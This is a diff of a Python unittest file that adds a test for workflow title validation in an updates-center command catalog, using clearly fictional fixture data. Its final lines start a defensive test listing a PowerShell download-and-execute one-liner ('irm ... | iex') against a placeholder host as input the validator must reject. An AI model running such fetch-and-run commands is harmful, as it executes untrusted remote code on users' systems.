@@ -118,6 +118,41 @@ class HubIntegrity(unittest.TestCase):
         with self.assertRaisesRegex(ValueError, 'unknown command'):
             build.validate_updates_center(broken)
 
+    def test_updates_center_workflow_titles_are_visible_text(self):
+        source = {
+            "schemaVersion": 1,
+            "commands": [{
+                "id": "fixture-command",
+                "title": "Fixture reference",
+                "category": "Application inventory",
+                "shell": "CMD",
+                "privilege": "None",
+                "risk": "read-only",
+                "summary": "Synthetic reference",
+                "code": "FICTIONAL TEXT ONLY",
+                "safety": "Never execute this fixture.",
+                "sourceUrl": "https://example.test/guide",
+                "sourceTitle": "Fixture guide",
+            }],
+            "workflows": [{"id": "example-workflow", "commandIds": ["fixture-command"]}],
+        }
+        for fields in ({}, {"title": None}, {"title": ""}, {"title": " \t "},
+                       {"title": False}, {"title": {"label": "Not text"}}):
+            with self.subTest(fields=fields):
+                invalid = copy.deepcopy(source)
+                invalid["workflows"][0].update(fields)
+                with self.assertRaisesRegex(ValueError, "example-workflow: update workflow requires title text"):
+                    build.validate_updates_center(invalid)
+
+        source["workflows"][0]["commandIds"] = ["unknown-fixture-command"]
+        with self.assertRaisesRegex(ValueError, "workflow references an unknown command"):
+            build.validate_updates_center(source)
+        source["workflows"][0]["commandIds"] = ["fixture-command"]
+        source["workflows"][0]["title"] = "  Guided inventory  "
+        before = copy.deepcopy(source)
+        build.validate_updates_center(source)
+        self.assertEqual(source, before)
+
     def test_updates_center_rejects_remote_pipe_execution(self):
         catalog = json.loads((ROOT / 'data/updates-center.json').read_text())
         for code in ('irm https://example.invalid/a.ps1 | iex',
